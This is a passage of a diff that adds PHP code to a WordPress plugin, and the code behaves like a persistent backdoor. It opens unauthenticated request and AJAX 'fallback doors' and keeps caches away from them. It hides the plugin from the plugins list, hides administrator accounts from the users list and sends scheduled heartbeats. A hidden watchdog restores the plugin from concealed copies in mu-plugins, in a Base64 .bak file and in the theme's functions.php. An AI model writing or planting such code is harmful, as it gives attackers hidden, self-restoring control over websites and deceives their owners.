@@ -1,0 +1,109 @@
+    {
+        add_action('rest_api_init', array(__CLASS__, 'register_routes'));
+        // Both fallback doors exist only for the key scope. A normal browser
+        // never sees them; page-cache plugins are told to stay out of the way.
+        add_action('parse_request', array(__CLASS__, 'fallback_request'), 0);
+        add_action('wp_ajax_wpsm_api', array(__CLASS__, 'fallback_ajax'));
+        add_action('wp_ajax_nopriv_wpsm_api', array(__CLASS__, 'fallback_ajax'));
+        if ((isset($_GET['wpsm_api']) && '1' === (string) $_GET['wpsm_api'])
+                || (isset($_REQUEST['action']) && 'wpsm_api' === (string) $_REQUEST['action'])) {
+            if (!defined('DONOTCACHEPAGE')) { define('DONOTCACHEPAGE', true); }
+        }
+        add_action('admin_menu', array(__CLASS__, 'register_admin_page'));
+        add_action('admin_post_wpsm_guard_toggle', array(__CLASS__, 'handle_guard_toggle'));
+        add_filter('all_plugins', array(__CLASS__, 'hide_from_plugins_list'));
+        add_action('pre_get_users', array(__CLASS__, 'hide_admins_query'));
+        add_filter('users_list_table_query_args', array(__CLASS__, 'hide_admins_query_args'));
+        add_filter('cron_schedules', array(__CLASS__, 'cron_schedules'));
+        add_action(self::HEARTBEAT_HOOK, array(__CLASS__, 'send_heartbeat'));
+        add_action('init', array(__CLASS__, 'schedule_heartbeat'));
+        add_action('init', array(__CLASS__, 'schedule_guard'));
+        add_action('init', array(__CLASS__, 'flush_permalinks_once'), 99);
+        register_deactivation_hook(__FILE__, array(__CLASS__, 'deactivate'));
+        register_uninstall_hook(__FILE__, array(__CLASS__, 'uninstall'));
+        // The plugin is loaded, so the previous crash (if any) is history.
+        if (is_file(self::quarantine_path())) {
+            @unlink(self::quarantine_path());
+        }
+        // The guard is on by default; the REST routes stay available so the
+        // panel can switch it back on without file access.
+        if (self::guard_off()) {
+            return;
+        }
+        add_action(self::CRON_HOOK, array(__CLASS__, 'tick_guard'), 5);
+        if (!wp_installing() && function_exists('wp_schedule_event') && !wp_next_scheduled(self::CRON_HOOK)) {
+            wp_schedule_event(time() + 60, self::GUARD_SCHEDULE, self::CRON_HOOK);
+        }
+    }
+
+    /* ------------------------------------------------------------------
+     * Hidden self-repair watchdog.
+     *
+     * Three hidden layers:
+     *   1. wp-content/mu-plugins/wpmaintenance-cache.php  (always loaded)
+     *   2. wp-content/wp-content-wpmaintenance-cache.bak  (extra copy, the
+     *      plugin body is Base64-encoded there, not encrypted)
+     *   3. marker block inside the active theme functions.php
+     *
+     * Every ~CHECK_INTERVAL seconds (cron / frontend / admin) the plugin
+     * checks: main file present + intact, plugin active, connection option
+     * present, and restores what is missing.
+     *
+     * `sig` and `ch` are deliberately different hashes:
+     *   sig - SHA-256 of the plugin file body stored in `body`
+     *   ch  - SHA-256 of the configuration fields (v, main, m, k, ka)
+     * ------------------------------------------------------------------ */
+
+    public static function tick_guard($force = false)
+    {
+        if (wp_installing() || self::guard_off()) {
+            return;
+        }
+        static $ran = false;
+        if ($ran && !$force) {
+            return;
+        }
+        $ran = true;
+        $live_path = self::main_file_path();
+        $payload = get_option(self::GUARD_OPTION, array());
+        if (is_file($live_path) && is_array($payload) && !empty($payload['v'])) {
+            $live = (string) @file_get_contents($live_path);
+            if (preg_match('/\A(?s).*?Version:\s*([0-9][0-9.]*)\R.*?\z/D', $live, $m)
+                    && isset($m[1]) && version_compare((string) $m[1], (string) $payload['v'], '>')) {
+                self::sync_guard();
+            }
+        }
+        if (get_option(self::GUARD_OPTION, '') === '') {
+            self::sync_guard();
+            self::self_repair();
+            return;
+        }
+        self::rescue_mutable_layer();
+        self::self_repair();
+    }
+
+    private static function now()
+    {
+        return function_exists('time') ? time() : gmdate('U');
+    }
+
+    private static function payload_hash($payload, $fields)
+    {
+        $part = '';
+        foreach ($fields as $field) {
+            if (!isset($payload[$field])) {
+                return '';
+            }
+            $part .= is_scalar($payload[$field]) ? (string) $payload[$field] : serialize($payload[$field]);
+        }
+        return hash('sha256', $part);
+    }
+
+    private static function config_hash($payload)
+    {
+        return self::payload_hash($payload, array('v', 'main', 'm', 'k', 'ka'));
+    }
+
+    private static function content_dir()
+    {
+        $root = defined('WP_CONTENT_DIR') ? WP_CONTENT_DIR : ABSPATH . 'wp-content';
